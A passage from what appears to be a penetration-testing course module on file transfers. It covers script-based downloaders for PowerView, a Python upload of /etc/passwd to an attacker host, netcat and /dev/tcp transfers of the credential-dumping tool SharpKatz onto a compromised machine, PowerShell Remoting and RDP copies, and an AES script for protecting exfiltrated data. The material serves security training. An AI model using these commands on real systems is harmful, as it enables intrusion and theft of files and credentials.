+<span class="hljs-title class_">BinStream</span>.<span class="hljs-title class_">SaveToFile</span>(<span class="hljs-title class_">WScript</span>.<span class="hljs-title class_">Arguments</span>(<span class="hljs-number">1</span>));
+</code></pre></div><p>We can use the following command from a Windows command prompt or PowerShell terminal to execute our JavaScript code and download a file.</p>
+<h4>Download a File Using JavaScript and cscript.exe</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; cscript.exe /nologo wget.js https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/dev/Recon/PowerView.ps1 PowerView.ps1
+</code></pre></div><hr>
+<h2 id="section-3-h2-5" class="anchored">VBScript</h2>
+<p><a href="https://en.wikipedia.org/wiki/VBScript" target="_blank" rel="noopener noreferrer">VBScript</a> ("Microsoft Visual Basic Scripting Edition") is an Active Scripting language developed by Microsoft that is modeled on Visual Basic. VBScript has been installed by default in every desktop release of Microsoft Windows since Windows 98.</p>
+<p>The following VBScript example can be used based on <a href="https://stackoverflow.com/questions/2973136/download-a-file-with-vbs" target="_blank" rel="noopener noreferrer">this</a>. We'll create a file called <code>wget.vbs</code> and save the following content:</p>
+<div class="code-block"><div class="code-head"><span>vbscript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-vbscript"><span class="hljs-keyword">dim</span> xHttp: <span class="hljs-keyword">Set</span> xHttp = <span class="hljs-built_in">createobject</span>(<span class="hljs-string">"Microsoft.XMLHTTP"</span>)
+<span class="hljs-keyword">dim</span> bStrm: <span class="hljs-keyword">Set</span> bStrm = <span class="hljs-built_in">createobject</span>(<span class="hljs-string">"Adodb.Stream"</span>)
+xHttp.Open <span class="hljs-string">"GET"</span>, WScript.Arguments.Item(<span class="hljs-number">0</span>), <span class="hljs-literal">False</span>
+xHttp.Send
+
+<span class="hljs-keyword">with</span> bStrm
+    .type = <span class="hljs-number">1</span>
+    .open
+    .write xHttp.responseBody
+    .savetofile WScript.Arguments.Item(<span class="hljs-number">1</span>), <span class="hljs-number">2</span>
+<span class="hljs-keyword">end</span> <span class="hljs-keyword">with</span>
+</code></pre></div><p>We can use the following command from a Windows command prompt or PowerShell terminal to execute our VBScript code and download a file.</p>
+<h4>Download a File Using VBScript and cscript.exe</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; cscript.exe /nologo wget.vbs https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/dev/Recon/PowerView.ps1 PowerView2.ps1
+</code></pre></div><hr>
+<h2 id="section-3-h2-6" class="anchored">Upload Operations using Python3</h2>
+<p>If we want to upload a file, we need to understand the functions in a particular programming language to perform the upload operation. The Python3 <a href="https://pypi.org/project/requests/" target="_blank" rel="noopener noreferrer">requests module</a> allows you to send HTTP requests (GET, POST, PUT, etc.) using Python. We can use the following code if we want to upload a file to our Python3 <a href="https://github.com/Densaugeo/uploadserver" target="_blank" rel="noopener noreferrer">uploadserver</a>.</p>
+<h4>Starting the Python uploadserver Module</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 -m uploadserver 
+
+File upload available at /upload
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+</code></pre></div><h4>Uploading a File Using a Python One-liner</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 -c 'import requests;requests.post("http://192.168.49.128:8000/upload",files={"files":open("/etc/passwd","rb")})'
+</code></pre></div><p>Let's divide this one-liner into multiple lines to understand each piece better.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment"># To use the requests function, we need to import the module first.</span>
+<span class="hljs-keyword">import</span> requests 
+
+<span class="hljs-comment"># Define the target URL where we will upload the file.</span>
+URL = <span class="hljs-string">"http://192.168.49.128:8000/upload"</span>
+
+<span class="hljs-comment"># Define the file we want to read, open it and save it in a variable.</span>
+file = <span class="hljs-built_in">open</span>(<span class="hljs-string">"/etc/passwd"</span>,<span class="hljs-string">"rb"</span>)
+
+<span class="hljs-comment"># Use a requests POST request to upload the file. </span>
+r = requests.<span class="hljs-title function_ invoke__">post</span>(url,files={<span class="hljs-string">"files"</span>:file})
+</code></pre></div><p>We can do the same with any other programming language. A good practice is picking one and trying to build an upload program.</p>
+<hr>
+<h2 id="section-3-h2-7" class="anchored">Section Recap</h2>
+<p>Understanding how we can use code to download and upload files may help us achieve our goals during a red teaming exercise, a penetration test, a CTF competition, an incident response exercise, a forensic investigation, or even in our day-to-day sysadmin work.</p>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>Miscellaneous File Transfer Methods<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>We've covered various methods for transferring files on Windows and Linux. We also covered ways to achieve the same goal using different programming languages, but there are still many more methods and applications that we can use.</p>
+<p>This section will cover alternative methods such as transferring files using <a href="https://en.wikipedia.org/wiki/Netcat" target="_blank" rel="noopener noreferrer">Netcat</a>, <a href="https://nmap.org/ncat/" target="_blank" rel="noopener noreferrer">Ncat</a> and using RDP and PowerShell sessions.</p>
+<hr>
+<h2 id="section-4-h2-1" class="anchored">Netcat</h2>
+<p><a href="https://sectools.org/tool/netcat/" target="_blank" rel="noopener noreferrer">Netcat</a> (often abbreviated to <code>nc</code>) is a computer networking utility for reading from and writing to network connections using TCP or UDP, which means that we can use it for file transfer operations.</p>
+<p>The original Netcat was <a href="http://seclists.org/bugtraq/1995/Oct/0028.html" target="_blank" rel="noopener noreferrer">released</a> by Hobbit in 1995, but it hasn't been maintained despite its popularity. The flexibility and usefulness of this tool prompted the Nmap Project to produce <a href="https://nmap.org/ncat/" target="_blank" rel="noopener noreferrer">Ncat</a>, a modern reimplementation that supports SSL, IPv6, SOCKS and HTTP proxies, connection brokering, and more.</p>
+<p>In this section, we will use both the original Netcat and Ncat.</p>
+<div class="card bg-light">
+     <div class="card-body">
+          <p class="mb-0"><b>Note:</b> <b>Ncat</b> is used in HackTheBox's PwnBox as nc, ncat, and netcat. </p>
+     </div>
+</div>
+<h2 id="section-4-h2-2" class="anchored">File Transfer with Netcat and Ncat</h2>
+<p>The target or attacking machine can be used to initiate the connection, which is helpful if a firewall prevents access to the target. Let's create an example and transfer a tool to our target.</p>
+<p>In this example, we'll transfer <a href="https://github.com/Flangvik/SharpCollection/raw/master/NetFramework_4.7_x64/SharpKatz.exe" target="_blank" rel="noopener noreferrer">SharpKatz.exe</a> from our Pwnbox onto the compromised machine. We'll do it using two methods. Let's work through the first one.</p>
+<p>We'll first start Netcat (<code>nc</code>) on the compromised machine, listening with option <code>-l</code>, selecting the port to listen with the option <code>-p 8000</code>, and redirect the <a href="https://en.wikipedia.org/wiki/Standard_streams#Standard_input_(stdin)" target="_blank" rel="noopener noreferrer">stdout</a> using a single greater-than <code>&gt;</code> followed by the filename, <code>SharpKatz.exe</code>.</p>
+<h4>NetCat - Compromised Machine - Listening on Port 8000</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">victim@target:~$ # Example using Original Netcat
+victim@target:~$ nc -l -p 8000 &gt; SharpKatz.exe
+</code></pre></div><p>If the compromised machine is using Ncat, we'll need to specify <code>--recv-only</code> to close the connection once the file transfer is finished.</p>
+<h4>Ncat - Compromised Machine - Listening on Port 8000</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">victim@target:~$ # Example using Ncat
+victim@target:~$ ncat -l -p 8000 --recv-only &gt; SharpKatz.exe
+</code></pre></div><p>From our attack host, we'll connect to the compromised machine on port 8000 using Netcat and send the file <a href="https://github.com/Flangvik/SharpCollection/raw/master/NetFramework_4.7_x64/SharpKatz.exe" target="_blank" rel="noopener noreferrer">SharpKatz.exe</a> as input to Netcat. The option <code>-q 0</code> will tell Netcat to close the connection once it finishes. That way, we'll know when the file transfer was completed.</p>
+<h4>Netcat - Attack Host - Sending File to Compromised machine</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">wget -q https://github.com/Flangvik/SharpCollection/raw/master/NetFramework_4.7_x64/SharpKatz.exe
+<span class="hljs-meta prompt_"># </span><span class="language-bash">Example using Original Netcat</span>
+nc -q 0 192.168.49.128 8000 &lt; SharpKatz.exe
+</code></pre></div><p>By utilizing Ncat on our attacking host, we can opt for <code>--send-only</code> rather than <code>-q</code>. The <code>--send-only</code> flag, when used in both connect and listen modes, prompts Ncat to terminate once its input is exhausted. Typically, Ncat would continue running until the network connection is closed, as the remote side may transmit additional data. However, with <code>--send-only</code>, there is no need to anticipate further incoming information.</p>
+<h4>Ncat - Attack Host - Sending File to Compromised machine</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">wget -q https://github.com/Flangvik/SharpCollection/raw/master/NetFramework_4.7_x64/SharpKatz.exe
+<span class="hljs-meta prompt_"># </span><span class="language-bash">Example using Ncat</span>
+ncat --send-only 192.168.49.128 8000 &lt; SharpKatz.exe
+</code></pre></div><p>Instead of listening on our compromised machine, we can connect to a port on our attack host to perform the file transfer operation. This method is useful in scenarios where there's a firewall blocking inbound connections. Let's listen on port 443 on our Pwnbox and send the file <a href="https://github.com/Flangvik/SharpCollection/raw/master/NetFramework_4.7_x64/SharpKatz.exe" target="_blank" rel="noopener noreferrer">SharpKatz.exe</a> as input to Netcat.</p>
+<h4>Attack Host - Sending File as Input to Netcat</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_"># </span><span class="language-bash">Example using Original Netcat</span>
+sudo nc -l -p 443 -q 0 &lt; SharpKatz.exe
+</code></pre></div><h4>Compromised Machine Connect to Netcat to Receive the File</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">victim@target:~$ # Example using Original Netcat
+victim@target:~$ nc 192.168.49.128 443 &gt; SharpKatz.exe
+</code></pre></div><p>Let's do the same with Ncat:</p>
+<h4>Attack Host - Sending File as Input to Ncat</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_"># </span><span class="language-bash">Example using Ncat</span>
+sudo ncat -l -p 443 --send-only &lt; SharpKatz.exe
+</code></pre></div><h4>Compromised Machine Connect to Ncat to Receive the File</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">victim@target:~$ # Example using Ncat
+victim@target:~$ ncat 192.168.49.128 443 --recv-only &gt; SharpKatz.exe
+</code></pre></div><p>If we don't have Netcat or Ncat on our compromised machine, Bash supports read/write operations on a pseudo-device file <a href="https://tldp.org/LDP/abs/html/devref1.html" target="_blank" rel="noopener noreferrer">/dev/TCP/</a>.</p>
+<p>Writing to this particular file makes Bash open a TCP connection to <code>host:port</code>, and this feature may be used for file transfers.</p>
+<h4>NetCat - Sending File as Input to Netcat</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_"># </span><span class="language-bash">Example using Original Netcat</span>
+sudo nc -l -p 443 -q 0 &lt; SharpKatz.exe
+</code></pre></div><h4>Ncat - Sending File as Input to Ncat</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_"># </span><span class="language-bash">Example using Ncat</span>
+sudo ncat -l -p 443 --send-only &lt; SharpKatz.exe
+</code></pre></div><h4>Compromised Machine Connecting to Netcat Using /dev/tcp to Receive the File</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">victim@target:~$ cat &lt; /dev/tcp/192.168.49.128/443 &gt; SharpKatz.exe
+</code></pre></div><div class="card bg-light">
+     <div class="card-body">
+          <p class="mb-0"><b>Note:</b> The same operation can be used to transfer files from the compromised host to our Pwnbox. </p>
+     </div>
+</div>
+<hr>
+<h2 id="section-4-h2-3" class="anchored">PowerShell Session File Transfer</h2>
+<p>We already talked about doing file transfers with PowerShell, but there may be scenarios where HTTP, HTTPS, or SMB are unavailable. If that's the case, we can use <a href="https://docs.microsoft.com/en-us/powershell/scripting/learn/remoting/running-remote-commands?view=powershell-7.2" target="_blank" rel="noopener noreferrer">PowerShell Remoting</a>, aka WinRM, to perform file transfer operations.</p>
+<p><a href="https://docs.microsoft.com/en-us/powershell/scripting/learn/remoting/running-remote-commands?view=powershell-7.2" target="_blank" rel="noopener noreferrer">PowerShell Remoting</a> allows us to execute scripts or commands on a remote computer using PowerShell sessions. Administrators commonly use PowerShell Remoting to manage remote computers in a network, and we can also use it for file transfer operations. By default, enabling PowerShell remoting creates both an HTTP and an HTTPS listener. The listeners run on default ports TCP/5985 for HTTP and TCP/5986 for HTTPS.</p>
+<p>To create a PowerShell Remoting session on a remote computer, we will need administrative access, be a member of the <code>Remote Management Users</code> group, or have explicit permissions for PowerShell Remoting in the session configuration. Let's create an example and transfer a file from <code>DC01</code> to <code>DATABASE01</code> and vice versa.</p>
+<p>We have a session as <code>Administrator</code> in <code>DC01</code>, the user has administrative rights on <code>DATABASE01</code>, and PowerShell Remoting is enabled. Let's use Test-NetConnection to confirm we can connect to WinRM.</p>
+<h4>From DC01 - Confirm WinRM port TCP 5985 is Open on DATABASE01.</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; whoami
+
+htb\administrator
+
+<span class="hljs-built_in">PS</span> C:\htb&gt; hostname
+
+DC01
+</code></pre></div><div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Test-NetConnection</span> <span class="hljs-literal">-ComputerName</span> DATABASE01 <span class="hljs-literal">-Port</span> <span class="hljs-number">5985</span>
+
+ComputerName     : DATABASE01
+RemoteAddress    : <span class="hljs-number">192.168</span>.<span class="hljs-number">1.101</span>
+RemotePort       : <span class="hljs-number">5985</span>
+InterfaceAlias   : Ethernet0
+SourceAddress    : <span class="hljs-number">192.168</span>.<span class="hljs-number">1.100</span>
+TcpTestSucceeded : True
+</code></pre></div><p>Because this session already has privileges over <code>DATABASE01</code>, we don't need to specify credentials. In the example below, a session is created to the remote computer named <code>DATABASE01</code> and stores the results in the variable named <code>$Session</code>.</p>
+<h4>Create a PowerShell Remoting Session to DATABASE01</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-variable">$Session</span> = <span class="hljs-built_in">New-PSSession</span> <span class="hljs-literal">-ComputerName</span> DATABASE01
+</code></pre></div><p>We can use the <code>Copy-Item</code> cmdlet to copy a file from our local machine <code>DC01</code> to the <code>DATABASE01</code> session we have <code>$Session</code> or vice versa.</p>
+<h4>Copy samplefile.txt from our Localhost to the DATABASE01 Session</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Copy-Item</span> <span class="hljs-literal">-Path</span> C:\samplefile.txt <span class="hljs-literal">-ToSession</span> <span class="hljs-variable">$Session</span> <span class="hljs-literal">-Destination</span> C:\Users\Administrator\Desktop\
+</code></pre></div><h4>Copy DATABASE.txt from DATABASE01 Session to our Localhost</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">Copy-Item</span> <span class="hljs-literal">-Path</span> <span class="hljs-string">"C:\Users\Administrator\Desktop\DATABASE.txt"</span> <span class="hljs-literal">-Destination</span> C:\ <span class="hljs-literal">-FromSession</span> <span class="hljs-variable">$Session</span>
+</code></pre></div><hr>
+<h2 id="section-4-h2-4" class="anchored">RDP</h2>
+<p>RDP (Remote Desktop Protocol) is commonly used in Windows networks for remote access. We can transfer files using RDP by copying and pasting. We can right-click and copy a file from the Windows machine we connect to and paste it into the RDP session.</p>
+<p>If we are connected from Linux, we can use <code>xfreerdp</code> or <code>rdesktop</code>. At the time of writing, <code>xfreerdp</code> and <code>rdesktop</code> allow copy from our target machine to the RDP session, but there may be scenarios where this may not work as expected.</p>
+<p>As an alternative to copy and paste, we can mount a local resource on the target RDP server. <code>rdesktop</code> or <code>xfreerdp</code> can be used to expose a local folder in the remote RDP session.</p>
+<div class="alert alert-primary fade show" role="alert">
+	<i class="mdi mdi-information-outline mr-2"></i>This section's virtual machine has Windows Defender enabled. Sharing directories that contain any type of malware might prompt Windows Defender to delete those files on your local machine.
+</div>
+<h4>Mounting a Linux Folder Using rdesktop</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">rdesktop 10.10.10.132 -d HTB -u administrator -p 'Password0@' -r disk:linux='/home/user/rdesktop/files'
+</code></pre></div><h4>Mounting a Linux Folder Using xfreerdp</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">xfreerdp /v:10.10.10.132 /d:HTB /u:administrator /p:'Password0@' /drive:linux,/home/plaintext/htb/academy/filetransfer
+</code></pre></div><p>To access the directory, we can connect to <code>\\tsclient\</code>, allowing us to transfer files to and from the RDP session.</p>
+<p><img class="md-image" src="../../assets/media/d9/d9fd23216e4345bd.webp" alt="Windows File Explorer showing a network folder named 'tsclient' with a subfolder 'linux'." width="780" height="596" loading="lazy" decoding="async" data-full="../../assets/media/d9/d9fd23216e4345bd.webp" data-caption="Windows File Explorer showing a network folder named 'tsclient' with a subfolder 'linux'."></p>
+<p>Alternatively, from Windows, the native <a href="https://docs.microsoft.com/en-us/windows-server/administration/windows-commands/mstsc" target="_blank" rel="noopener noreferrer">mstsc.exe</a> remote desktop client can be used.</p>
+<p><img class="md-image" src="../../assets/media/38/38d5e31ab3ad9d87.webp" alt="Remote Desktop Connection settings showing options for configuring remote audio, keyboard shortcuts, and local resources like printers and drives." width="1155" height="822" loading="lazy" decoding="async" data-full="../../assets/media/38/38d5e31ab3ad9d87.webp" data-caption="Remote Desktop Connection settings showing options for configuring remote audio, keyboard shortcuts, and local resources like printers and drives."></p>
+<p>After selecting the drive, we can interact with it in the remote session that follows.</p>
+<div class="card bg-light">
+     <div class="card-body">
+          <p class="mb-0"><b>Note:</b> This drive is not accessible to any other users logged on to the target computer, even if they manage to hijack the RDP session. </p>
+     </div>
+</div>
+<hr>
+<h2 id="section-4-h2-5" class="anchored">Practice Makes Perfect</h2>
+<p>It's worth referencing this section or creating your own notes on these techniques and applying them to labs in other modules in the Penetration Tester Job Role Path and beyond. Some modules/sections where these could come in handy include:</p>
+<ul>
+<li><code>Active Directory Enumeration and Attacks</code> - Skills Assessments 1 &amp; 2</li>
+<li>Throughout the <code>Pivoting, Tunnelling &amp; Port Forwarding</code> module</li>
+<li>Throughout the <code>Attacking Enterprise Networks</code> module</li>
+<li>Throughout the <code>Shells &amp; Payloads</code> module</li>
+</ul>
+<p>You never know what you're up against until you start a lab (or real-world assessment). Once you master one technique in this section or other sections of this module, try another. By the time you finish the Penetration Tester Job Role Path, it would be great to have tried most, if not all, of these techniques. This will help with your "muscle memory" and give you ideas of how to upload/download files when you face a different environment with certain restrictions that make one easier method fail. In the next section, we'll discuss protecting our file transfers when dealing with sensitive data.</p>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>Protected File Transfers<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>As penetration testers, we often gain access to highly sensitive data such as user lists, credentials (i.e., downloading the NTDS.dit file for offline password cracking), and enumeration data that can contain critical information about the organization's network infrastructure, and Active Directory (AD) environment, etc. Therefore, it is essential to encrypt this data or use encrypted data connections such as SSH, SFTP, and HTTPS. However, sometimes these options are not available to us, and a different approach is required.</p>
+<div class="alert alert-primary fade show" role="alert">
+	<i class="mdi mdi-information-outline mr-2"></i>Note: Unless specifically requested by a client, we do not recommend exfiltrating data such as Personally Identifiable Information (PII), financial data (i.e., credit card numbers), trade secrets, etc., from a client environment. Instead, if attempting to test Data Loss Prevention (DLP) controls/egress filtering protections, create a file with dummy data that mimics the data that the client is trying to protect.
+</div>
+<p>Therefore, encrypting the data or files before a transfer is often necessary to prevent the data from being read if intercepted in transit.</p>
+<p>Data leakage during a penetration test could have severe consequences for the penetration tester, their company, and the client. As information security professionals, we must act professionally and responsibly and take all measures to protect any data we encounter during an assessment.</p>
+<hr>
+<h2 id="section-5-h2-1" class="anchored">File Encryption on Windows</h2>
+<p>Many different methods can be used to encrypt files and information on Windows systems. One of the simplest methods is the <a href="https://www.powershellgallery.com/packages/DRTools/4.0.2.3/Content/Functions%5CInvoke-AESEncryption.ps1" target="_blank" rel="noopener noreferrer">Invoke-AESEncryption.ps1</a> PowerShell script. This script is small and provides encryption of files and strings.</p>
+<h4>Invoke-AESEncryption.ps1</h4>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell">
+.EXAMPLE
+<span class="hljs-built_in">Invoke-AESEncryption</span> <span class="hljs-literal">-Mode</span> Encrypt <span class="hljs-literal">-Key</span> <span class="hljs-string">"p@ssw0rd"</span> <span class="hljs-literal">-Text</span> <span class="hljs-string">"Secret Text"</span> 
+
+Description
+<span class="hljs-literal">-----------</span>
+Encrypts the string <span class="hljs-string">"Secret Test"</span> and outputs a Base64 encoded ciphertext.
+ 
+.EXAMPLE
+<span class="hljs-built_in">Invoke-AESEncryption</span> <span class="hljs-literal">-Mode</span> Decrypt <span class="hljs-literal">-Key</span> <span class="hljs-string">"p@ssw0rd"</span> <span class="hljs-literal">-Text</span> <span class="hljs-string">"LtxcRelxrDLrDB9rBD6JrfX/czKjZ2CUJkrg++kAMfs="</span>
+ 
+Description
+<span class="hljs-literal">-----------</span>
+Decrypts the Base64 encoded string <span class="hljs-string">"LtxcRelxrDLrDB9rBD6JrfX/czKjZ2CUJkrg++kAMfs="</span> and outputs plain text.
+ 
+.EXAMPLE
+<span class="hljs-built_in">Invoke-AESEncryption</span> <span class="hljs-literal">-Mode</span> Encrypt <span class="hljs-literal">-Key</span> <span class="hljs-string">"p@ssw0rd"</span> <span class="hljs-literal">-Path</span> file.bin
+ 
+Description
+<span class="hljs-literal">-----------</span>
+Encrypts the file <span class="hljs-string">"file.bin"</span> and outputs an encrypted file <span class="hljs-string">"file.bin.aes"</span>
+ 
+.EXAMPLE
+<span class="hljs-built_in">Invoke-AESEncryption</span> <span class="hljs-literal">-Mode</span> Decrypt <span class="hljs-literal">-Key</span> <span class="hljs-string">"p@ssw0rd"</span> <span class="hljs-literal">-Path</span> file.bin.aes
+ 
+Description
+<span class="hljs-literal">-----------</span>
+Decrypts the file <span class="hljs-string">"file.bin.aes"</span> and outputs the decrypted file <span class="hljs-string">"file.bin"</span>
+<span class="hljs-comment">#&gt;</span>
+<span class="hljs-function"><span class="hljs-keyword">function</span> <span class="hljs-title">Invoke-AESEncryption</span></span> {
+    [<span class="hljs-type">CmdletBinding</span>()]
+    [<span class="hljs-type">OutputType</span>([<span class="hljs-built_in">string</span>])]
+    <span class="hljs-keyword">Param</span>
+    (
+        [<span class="hljs-type">Parameter</span>(<span class="hljs-type">Mandatory</span> = <span class="hljs-variable">$true</span>)]
+        [<span class="hljs-type">ValidateSet</span>(<span class="hljs-string">'Encrypt'</span>, <span class="hljs-string">'Decrypt'</span>)]
+        [<span class="hljs-built_in">String</span>]<span class="hljs-variable">$Mode</span>,
+
+        [<span class="hljs-type">Parameter</span>(<span class="hljs-type">Mandatory</span> = <span class="hljs-variable">$true</span>)]
+        [<span class="hljs-built_in">String</span>]<span class="hljs-variable">$Key</span>,
+
+        [<span class="hljs-type">Parameter</span>(<span class="hljs-type">Mandatory</span> = <span class="hljs-variable">$true</span>, <span class="hljs-type">ParameterSetName</span> = <span class="hljs-string">"CryptText"</span>)]
+        [<span class="hljs-built_in">String</span>]<span class="hljs-variable">$Text</span>,
+
+        [<span class="hljs-type">Parameter</span>(<span class="hljs-type">Mandatory</span> = <span class="hljs-variable">$true</span>, <span class="hljs-type">ParameterSetName</span> = <span class="hljs-string">"CryptFile"</span>)]
+        [<span class="hljs-built_in">String</span>]<span class="hljs-variable">$Path</span>
+    )
+
+    <span class="hljs-keyword">Begin</span> {
+        <span class="hljs-variable">$shaManaged</span> = <span class="hljs-built_in">New-Object</span> System.Security.Cryptography.SHA256Managed
+        <span class="hljs-variable">$aesManaged</span> = <span class="hljs-built_in">New-Object</span> System.Security.Cryptography.AesManaged
+        <span class="hljs-variable">$aesManaged</span>.Mode = [<span class="hljs-type">System.Security.Cryptography.CipherMode</span>]::CBC
+        <span class="hljs-variable">$aesManaged</span>.Padding = [<span class="hljs-type">System.Security.Cryptography.PaddingMode</span>]::Zeros
+        <span class="hljs-variable">$aesManaged</span>.BlockSize = <span class="hljs-number">128</span>
+        <span class="hljs-variable">$aesManaged</span>.KeySize = <span class="hljs-number">256</span>
+    }
+
+    <span class="hljs-keyword">Process</span> {
+        <span class="hljs-variable">$aesManaged</span>.Key = <span class="hljs-variable">$shaManaged</span>.ComputeHash([<span class="hljs-type">System.Text.Encoding</span>]::UTF8.GetBytes(<span class="hljs-variable">$Key</span>))
+
+        <span class="hljs-keyword">switch</span> (<span class="hljs-variable">$Mode</span>) {
+            <span class="hljs-string">'Encrypt'</span> {
+                <span class="hljs-keyword">if</span> (<span class="hljs-variable">$Text</span>) {<span class="hljs-variable">$plainBytes</span> = [<span class="hljs-type">System.Text.Encoding</span>]::UTF8.GetBytes(<span class="hljs-variable">$Text</span>)}
+                
+                <span class="hljs-keyword">if</span> (<span class="hljs-variable">$Path</span>) {
+                    <span class="hljs-variable">$File</span> = <span class="hljs-built_in">Get-Item</span> <span class="hljs-literal">-Path</span> <span class="hljs-variable">$Path</span> <span class="hljs-literal">-ErrorAction</span> SilentlyContinue
+                    <span class="hljs-keyword">if</span> (!<span class="hljs-variable">$File</span>.FullName) {
+                        <span class="hljs-built_in">Write-Error</span> <span class="hljs-literal">-Message</span> <span class="hljs-string">"File not found!"</span>
+                        <span class="hljs-keyword">break</span>
+                    }
+                    <span class="hljs-variable">$plainBytes</span> = [<span class="hljs-type">System.IO.File</span>]::ReadAllBytes(<span class="hljs-variable">$File</span>.FullName)
+                    <span class="hljs-variable">$outPath</span> = <span class="hljs-variable">$File</span>.FullName + <span class="hljs-string">".aes"</span>
+                }
+
+                <span class="hljs-variable">$encryptor</span> = <span class="hljs-variable">$aesManaged</span>.CreateEncryptor()
+                <span class="hljs-variable">$encryptedBytes</span> = <span class="hljs-variable">$encryptor</span>.TransformFinalBlock(<span class="hljs-variable">$plainBytes</span>, <span class="hljs-number">0</span>, <span class="hljs-variable">$plainBytes</span>.Length)
+                <span class="hljs-variable">$encryptedBytes</span> = <span class="hljs-variable">$aesManaged</span>.IV + <span class="hljs-variable">$encryptedBytes</span>
+                <span class="hljs-variable">$aesManaged</span>.Dispose()
+
+                <span class="hljs-keyword">if</span> (<span class="hljs-variable">$Text</span>) {<span class="hljs-keyword">return</span> [<span class="hljs-type">System.Convert</span>]::ToBase64String(<span class="hljs-variable">$encryptedBytes</span>)}
+                
+                <span class="hljs-keyword">if</span> (<span class="hljs-variable">$Path</span>) {
+                    [<span class="hljs-type">System.IO.File</span>]::WriteAllBytes(<span class="hljs-variable">$outPath</span>, <span class="hljs-variable">$encryptedBytes</span>)
+                    (<span class="hljs-built_in">Get-Item</span> <span class="hljs-variable">$outPath</span>).LastWriteTime = <span class="hljs-variable">$File</span>.LastWriteTime
+                    <span class="hljs-keyword">return</span> <span class="hljs-string">"File encrypted to <span class="hljs-variable">$outPath</span>"</span>
+                }
+            }
+
+            <span class="hljs-string">'Decrypt'</span> {
